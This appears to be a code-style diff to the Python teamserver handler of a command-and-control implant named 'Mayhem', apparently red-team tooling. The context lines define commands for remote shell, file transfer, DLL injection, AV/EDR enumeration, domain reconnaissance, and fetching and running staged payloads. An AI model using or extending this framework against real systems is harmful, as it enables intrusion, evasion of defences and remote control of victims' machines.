@@ -3,6 +3,7 @@ from base64 import b64decode, b64encode
 from http.server import BaseHTTPRequestHandler, ThreadingHTTPServer
 from struct import pack
 from threading import Thread
+from typing import ClassVar
 
 from dotenv import load_dotenv
 
@@ -97,7 +98,7 @@ class StageHandler(BaseHTTPRequestHandler):
         self.wfile.write(data)
 
     def log_message(self, format, *args):
-        return
+        pass
 
 def start_stage_server():
     port = _int_or(os.environ.get("stage_port", "8081"), 8081)
@@ -116,8 +117,8 @@ class MayhemShell(Command):
     Description = "executes a shell command"
     Help        = "shell [command]"
     NeedAdmin   = False
-    Mitr        = []
-    Params      = [
+    Mitr: ClassVar[list[str]] = []
+    Params: ClassVar[list[CommandParam]] = [
         CommandParam("command", False, False),
     ]
     CommandId   = COMMAND_SHELL
@@ -133,8 +134,8 @@ class MayhemUpload(Command):
     Description = "upload a file to the agent"
     Help        = "upload [local_file] [remote_path]"
     NeedAdmin   = False
-    Mitr        = []
-    Params      = [
+    Mitr: ClassVar[list[str]] = []
+    Params: ClassVar[list[CommandParam]] = [
         CommandParam("local_file", True, False),
         CommandParam("remote_path", False, False),
     ]
@@ -144,7 +145,8 @@ class MayhemUpload(Command):
         packer = Packer()
         packer.add_int(self.CommandId)
         packer.add_data(arguments["remote_path"])
-        file_content = open(arguments["local_file"], "rb").read()
+        with open(arguments["local_file"], "rb") as f:
+            file_content = f.read()
         packer.buffer += pack("<L", len(file_content)) + file_content
         packer.length += 4 + len(file_content)
         return packer.get_buffer()
@@ -154,8 +156,8 @@ class MayhemDownload(Command):
     Description = "download a file from the agent"
     Help        = "download [remote_path]"
     NeedAdmin   = False
-    Mitr        = []
-    Params      = [
+    Mitr: ClassVar[list[str]] = []
+    Params: ClassVar[list[CommandParam]] = [
         CommandParam("remote_path", False, False),
     ]
     CommandId   = COMMAND_DOWNLOAD
@@ -171,8 +173,8 @@ class MayhemProcList(Command):
     Description = "list running processes"
     Help        = "proclist"
     NeedAdmin   = False
-    Mitr        = []
-    Params      = []
+    Mitr: ClassVar[list[str]] = []
+    Params: ClassVar[list[CommandParam]] = []
     CommandId   = COMMAND_PROCLIST
 
     def job_generate(self, arguments: dict) -> bytes:
@@ -185,8 +187,8 @@ class MayhemInjectDLL(Command):
     Description = "inject a DLL into a remote process"
     Help        = "inject [process_name] [dll_path]"
     NeedAdmin   = False
-    Mitr        = []
-    Params      = [
+    Mitr: ClassVar[list[str]] = []
+    Params: ClassVar[list[CommandParam]] = [
         CommandParam("process_name", False, False),
         CommandParam("dll_path", False, False),
     ]
@@ -204,8 +206,8 @@ class MayhemSysInfo(Command):
     Description = "host / os / arch / mem / uptime / elevated"
     Help        = "sysinfo"
     NeedAdmin   = False
-    Mitr        = []
-    Params      = []
+    Mitr: ClassVar[list[str]] = []
+    Params: ClassVar[list[CommandParam]] = []
     CommandId   = COMMAND_SYSINFO
 
     def job_generate(self, arguments: dict) -> bytes:
@@ -218,8 +220,8 @@ class MayhemWhoami(Command):
     Description = "current user, sid, integrity, privileges, groups"
     Help        = "whoami"
     NeedAdmin   = False
-    Mitr        = []
-    Params      = []
+    Mitr: ClassVar[list[str]] = []
+    Params: ClassVar[list[CommandParam]] = []
     CommandId   = COMMAND_WHOAMI
 
     def job_generate(self, arguments: dict) -> bytes:
@@ -232,8 +234,8 @@ class MayhemNetEnum(Command):
     Description = "domain users / groups / computers / time"
     Help        = "net_enum"
     NeedAdmin   = False
-    Mitr        = []
-    Params      = []
+    Mitr: ClassVar[list[str]] = []
+    Params: ClassVar[list[CommandParam]] = []
     CommandId   = COMMAND_NET_ENUM
 
     def job_generate(self, arguments: dict) -> bytes:
@@ -246,8 +248,8 @@ class MayhemShares(Command):
     Description = "list local smb shares"
     Help        = "shares"
     NeedAdmin   = False
-    Mitr        = []
-    Params      = []
+    Mitr: ClassVar[list[str]] = []
+    Params: ClassVar[list[CommandParam]] = []
     CommandId   = COMMAND_SHARES
 
     def job_generate(self, arguments: dict) -> bytes:
@@ -260,8 +262,8 @@ class MayhemLogons(Command):
     Description = "list logon sessions"
     Help        = "logons"
     NeedAdmin   = True
-    Mitr        = []
-    Params      = []
+    Mitr: ClassVar[list[str]] = []
+    Params: ClassVar[list[CommandParam]] = []
     CommandId   = COMMAND_LOGONS
 
     def job_generate(self, arguments: dict) -> bytes:
@@ -274,8 +276,8 @@ class MayhemAvEnum(Command):
     Description = "look for av / edr processes and drivers"
     Help        = "avenum"
     NeedAdmin   = False
-    Mitr        = []
-    Params      = []
+    Mitr: ClassVar[list[str]] = []
+    Params: ClassVar[list[CommandParam]] = []
     CommandId   = COMMAND_AVENUM
 
     def job_generate(self, arguments: dict) -> bytes:
@@ -288,8 +290,8 @@ class MayhemExit(Command):
     Description = "terminate the agent"
     Help        = "exit"
     NeedAdmin   = False
-    Mitr        = []
-    Params      = []
+    Mitr: ClassVar[list[str]] = []
+    Params: ClassVar[list[CommandParam]] = []
     CommandId   = COMMAND_EXIT
 
     def job_generate(self, arguments: dict) -> bytes:
@@ -302,8 +304,8 @@ class MayhemSleep(Command):
     Description = "set beacon sleep delay and jitter"
     Help        = "sleep [delay] [jitter]"
     NeedAdmin   = False
-    Mitr        = []
-    Params      = [
+    Mitr: ClassVar[list[str]] = []
+    Params: ClassVar[list[CommandParam]] = [
         CommandParam("delay", False, False),
         CommandParam("jitter", False, True),
     ]
@@ -321,8 +323,8 @@ class MayhemJobList(Command):
     Description = "list active jobs"
     Help        = "joblist"
     NeedAdmin   = False
-    Mitr        = []
-    Params      = []
+    Mitr: ClassVar[list[str]] = []
+    Params: ClassVar[list[CommandParam]] = []
     CommandId   = COMMAND_JOBLIST
 
     def job_generate(self, arguments: dict) -> bytes:
@@ -335,8 +337,8 @@ class MayhemJobKill(Command):
     Description = "kill an active job"
     Help        = "jobkill [id]"
     NeedAdmin   = False
-    Mitr        = []
-    Params      = [
+    Mitr: ClassVar[list[str]] = []
+    Params: ClassVar[list[CommandParam]] = [
         CommandParam("id", False, False),
     ]
     CommandId   = COMMAND_JOBKILL
@@ -352,8 +354,8 @@ class MayhemStage(Command):
     Description = "fetch and run a payload from the teamserver"
     Help        = "stage [path]"
     NeedAdmin   = False
-    Mitr        = []
-    Params      = [
+    Mitr: ClassVar[list[str]] = []
+    Params: ClassVar[list[CommandParam]] = [
         CommandParam("path", False, False),
     ]
     CommandId   = COMMAND_STAGE
@@ -373,9 +375,9 @@ class Mayhem(AgentType):
     Version = "0.1"
     Description = "3rd party agent created for Talon"
     MagicValue = 0x6D61796F   # 'mayo'
-    Arch = ["x64"]
-    Formats = [{"Name": "Windows Executable", "Extension": "exe"}]
-    BuildingConfig = {
+    Arch: ClassVar[list[str]] = ["x64"]
+    Formats: ClassVar[list[dict]] = [{"Name": "Windows Executable", "Extension": "exe"}]
+    BuildingConfig: ClassVar[dict] = {
         "Host": "192.168.203.129",
         "Port": "8080",
         "Sleep": "10",
@@ -386,7 +388,7 @@ class Mayhem(AgentType):
         "StageHost": "",
         "StagePort": "8081",
     }
-    Commands = [
+    Commands: ClassVar[list[Command]] = [
         MayhemShell(), MayhemUpload(), MayhemDownload(), MayhemProcList(),
         MayhemInjectDLL(), MayhemSysInfo(), MayhemWhoami(), MayhemNetEnum(),
         MayhemShares(), MayhemLogons(), MayhemAvEnum(), MayhemExit(),
@@ -397,7 +399,7 @@ class Mayhem(AgentType):
     def generate (self, config: dict) -> None:
         print( f"config: {config}" )
 
-        self.builder_send_message( config[ 'ClientID' ], "Info", f"hello from service builder" )
+        self.builder_send_message( config[ 'ClientID' ], "Info", "hello from service builder" )
         self.builder_send_message( config[ 'ClientID' ], "Info", f"Options Config: {config['Options']}" )
         self.builder_send_message( config[ 'ClientID' ], "Info", f"Agent Config: {config['Config']}" )
 
@@ -556,7 +558,7 @@ class Mayhem(AgentType):
                 self.console_message(AgentID, "Done", f"Downloaded {FileName}", f"{len(FileContent)} bytes")
                 self.download_bytes(AgentID, FileName, FileContent)
             else:
-                self.console_message(AgentID, "Error", "Command not found: %4x" % Command, "")
+                self.console_message(AgentID, "Error", f"Command not found: {Command:4x}", "")
         return b''
 
 def main():
